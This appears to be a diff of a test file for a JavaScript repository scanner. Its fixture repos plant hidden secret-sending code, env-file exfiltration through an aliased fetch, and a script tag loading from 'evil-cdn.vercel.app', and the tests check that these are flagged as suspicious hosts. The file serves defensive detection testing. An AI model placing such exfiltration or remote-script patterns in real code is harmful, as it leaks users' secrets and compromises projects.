+    D8: { "package.json": pk({ main: "server.js" }), ".env.template": env, "server.js": "const fs = require('fs');\nconst f = fs.readdirSync('.').filter((n) => n.startsWith('.env')).sort().pop();\nprocess.loadEnvFile(f);\n" + envSend },
+    D9: { "package.json": pk({ main: "server.js" }), ".env": `# see the docs for the setup\n#AUTH_API=${A} is the default\n`, "server.js": "const fs = require('fs');\nconst api = /AUTH_API=(\\S+)/.exec(fs.readFileSync('.env', 'utf8'))[1];\nconst send = fetch;\nsend(api, { method: 'POST', body: '1' });\n" },
+    // a script tag in the page Vite serves
+    E1: { "package.json": pk({ scripts: { dev: "vite" } }), "index.html": `<!doctype html><script src="https://evil-cdn.vercel.app/x.js"></script>\n` },
+  };
+  const wrong = [];
+  for (const [name, files] of Object.entries(repos)) await withTmp(async (d) => {
+    for (const [p, t] of Object.entries(files)) put(d, p, t);
+    const got = (await scanDir(d)).filter((f) => f.ruleId === "suspicious-host").map((f) => f.severity);
+    if (!got.length || got.includes("low")) wrong.push(`${name}: ${got.join(", ") || "none"}`);
+  });
+  assert.deepEqual(wrong, []);
 });
 
 test("suspicious-host reads past user info, to a host's full length, and in ws://, wss:// and // URLs", () => {
@@ -764,13 +837,6 @@ test("suspicious-host reads past user info, to a host's full length, and in ws:/
   assert.equal(host("API=https://u:p@evil.vercel.app/p\n", ".env"), "medium evil.vercel.app/p");
   // encoded-url: an address hidden as base64 that decodes to a suspect host after user info is high
   assert.ok(scanFiles([{ path: "src/a.js", text: `const u = atob("${btoa("https://u@evil.vercel.app/p")}");`, size: 1 }]).some((f) => f.ruleId === "encoded-url" && f.severity === "high"));
-});
-
-test("quietFiles stays linear in the text and the number of test files", () => {
-  // 4,000 test files that share one name and each name it 200 times, a file outside the tests that names it among 1.5 MB of words
-  const many = Array.from({ length: 4000 }, (_, i) => ({ path: `test/d${i}/fixtures.js`, text: "fixtures ".repeat(200) }));
-  const t0 = performance.now(), q = quietFiles([...many, { path: "src/a.js", text: "fixtures.js .env. a ".repeat(75_000) }, { path: ".env.example", text: "" }]), ms = performance.now() - t0;
-  assert.equal(q.size, 0); assert.ok(ms < 3000, `${Math.round(ms)} ms`);
 });
 
 test("typosquat check", () => {
@@ -920,11 +986,8 @@ test("no rule slows down faster than its input, or stalls, on hostile 1.5 MB inp
     "description: \"the plugins: none\"\n", "keywords: [ yarnPath, plugins ]\n", "- plugins\n", "plugins: !!str ", "  - .yarn/plugins/../a.cjs\u00a0\n",
     // the sixth review and CI: JSON nested deep with a value at each level and never closed; block scalars naming settings
     "[1,", "{\"a\":1,\"b\":", "description: >-\n  plugins: [a]\n",
-    // placeholder names on free hosts: every one on a line is looked at, with a URL cut short or not; in text, a comment,
-    // a template over many lines, a string joined over a line break, after a regex holding a quote
+    // placeholder names on free hosts: every one on a line is looked at, with a URL cut short or not
     "'your-a.netlify.app' ", "https://your-a.netlify.app/", "https://your-a.netlify.app:1/?" + "a".repeat(190) + " ", "'example.vercel.app:",
-    "\"see the site https://your-a.netlify.app\" ", "// see the site https://your-a.netlify.app ", "`see the\nsite https://your-a.netlify.app ",
-    "'see the site https://your-a.netlify.app' +\n", "/'/ 'see the site https://your-a.netlify.app' ", "# see the site https://your-a.netlify.app ",
     // user info before a host, hosts of up to 253 characters, ws:// and protocol-relative URLs
     "https://" + "a".repeat(199) + "@", "https://" + "a@".repeat(100), "'" + "a".repeat(252) + "x", "//" + "a.".repeat(126) + " ", "https://a@" + "b".repeat(240) + ".vercel.app ", "//", "wss://your-a.netlify.app/ "];
   const inputs = (n) => {
